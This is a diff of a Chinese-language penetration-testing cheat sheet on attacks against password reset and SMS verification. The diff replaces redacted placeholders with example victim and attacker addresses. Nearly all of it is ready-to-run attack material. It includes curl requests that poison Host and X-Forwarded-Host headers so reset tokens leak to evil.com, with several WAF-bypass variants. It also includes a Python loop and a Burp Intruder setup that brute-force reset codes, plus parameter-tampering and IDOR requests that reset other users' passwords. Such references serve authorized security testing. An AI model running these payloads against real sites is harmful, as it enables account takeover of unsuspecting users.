@@ -189,7 +189,7 @@ done
 # 获取验证码后，用同一验证码尝试不同账户
 
 # 场景4: 验证码泄露在响应中
-curl -v -d "phone=<PHONE-REDACTED>&action=send_code" "http://target.com/api/sms"
+curl -v -d "phone=13800138000&action=send_code" "http://target.com/api/sms"
 # 检查响应头/响应体是否包含验证码
 ```
 
@@ -418,7 +418,7 @@ POST /forgot-password HTTP/1.1
 Host: evil.com
 Content-Type: application/x-www-form-urlencoded
 
-email=<EMAIL-REDACTED>
+email=victim@target.com
 # 重置链接将变为: http://evil.com/reset?token=xxx
 
 # 2. X-Forwarded-Host投毒:
@@ -426,14 +426,14 @@ POST /forgot-password HTTP/1.1
 Host: target.com
 X-Forwarded-Host: evil.com
 
-email=<EMAIL-REDACTED>
+email=victim@target.com
 
 # 3. 双Host头:
 POST /forgot-password HTTP/1.1
 Host: target.com
 Host: evil.com
 
-email=<EMAIL-REDACTED>
+email=victim@target.com
 
 # 4. 通过Burp Collaborator验证:
 Host: BURP-COLLABORATOR-ID.burpcollaborator.net
@@ -444,21 +444,21 @@ _验证码过短_
 ```
 # 密码重置验证码爆破:
 # 1. 发送重置验证码请求:
-curl -d "email=<EMAIL-REDACTED>" "http://target.com/forgot-password"
+curl -d "email=victim@target.com" "http://target.com/forgot-password"
 
 # 2. 四位数字验证码爆破(0000-9999):
 # Burp Intruder设置:
 POST /reset-password HTTP/1.1
 Content-Type: application/x-www-form-urlencoded
 
-email=<EMAIL-REDACTED>&code=§0000§
+email=victim@target.com&code=§0000§
 # Payload: Numbers, From 0, To 9999, Min/Max 4 digits
 
 # 3. 六位验证码爆破(需更多时间):
 import requests
 for code in range(0, 999999):
     r = requests.post('http://target.com/reset-password',
-        data={'email':'<EMAIL-REDACTED>','code':f'{code:06d}'})
+        data={'email':'victim@target.com','code':f'{code:06d}'})
     if 'success' in r.text or r.status_code == 302:
         print(f'Valid code: {code:06d}')
         break
@@ -502,7 +502,7 @@ _测试密码重置流程中的各种逻辑漏洞_
 ```
 # 1. 参数篡改 - 修改邮箱/手机号:
 # 发送重置请求时替换接收邮箱
-curl -d "email=<EMAIL-REDACTED>&notify_email=<EMAIL-REDACTED>"   "http://target.com/api/password-reset"
+curl -d "email=victim@target.com&notify_email=attacker@evil.com"   "http://target.com/api/password-reset"
 
 # 2. IDOR - 直接使用他人的重置Token/UID:
 curl -d "token=VALID_TOKEN&uid=OTHER_USER_ID&new_password=hacked123"   "http://target.com/api/password-reset/confirm"
@@ -514,7 +514,7 @@ curl -d "uid=123&new_password=test12345"   "http://target.com/api/password-reset
 curl -d "token=ALREADY_USED_TOKEN&new_password=newpass123"   "http://target.com/api/password-reset/confirm"
 
 # 5. 密码重置投毒(Host头注入):
-curl -H "Host: evil.com" -H "X-Forwarded-Host: evil.com"   -d "email=<EMAIL-REDACTED>" "http://target.com/api/password-reset"
+curl -H "Host: evil.com" -H "X-Forwarded-Host: evil.com"   -d "email=victim@target.com" "http://target.com/api/password-reset"
 # 受害者收到的重置链接: http://evil.com/reset?token=xxx
 ```
 
@@ -524,17 +524,17 @@ curl -H "Host: evil.com" -H "X-Forwarded-Host: evil.com"   -d "email=<EMAIL-REDA
 _Host头投毒的多种WAF绕过变体_
 ```
 # 标准Host头投毒:
-curl -H "Host: evil.com" -d "email=<EMAIL-REDACTED>" "http://target.com/forgot"
+curl -H "Host: evil.com" -d "email=victim@target.com" "http://target.com/forgot"
 
 # X-Forwarded-Host(常被Web框架信任):
-curl -H "X-Forwarded-Host: evil.com" -d "email=<EMAIL-REDACTED>" "http://target.com/forgot"
+curl -H "X-Forwarded-Host: evil.com" -d "email=victim@target.com" "http://target.com/forgot"
 
 # 多Host头:
-curl -H "Host: target.com" -H "Host: evil.com" -d "email=<EMAIL-REDACTED>" "http://target.com/forgot"
+curl -H "Host: target.com" -H "Host: evil.com" -d "email=victim@target.com" "http://target.com/forgot"
 
 # Host中注入端口:
-curl -H "Host: <EMAIL-REDACTED>" -d "email=<EMAIL-REDACTED>" "http://target.com/forgot"
-curl -H "Host: target.com:evil.com" -d "email=<EMAIL-REDACTED>" "http://target.com/forgot"
+curl -H "Host: target.com@evil.com" -d "email=victim@target.com" "http://target.com/forgot"
+curl -H "Host: target.com:evil.com" -d "email=victim@target.com" "http://target.com/forgot"
 
 # 绝对URL覆盖Host:
 curl "http://target.com/forgot" -H "Host: evil.com" --request-target "http://target.com/forgot"
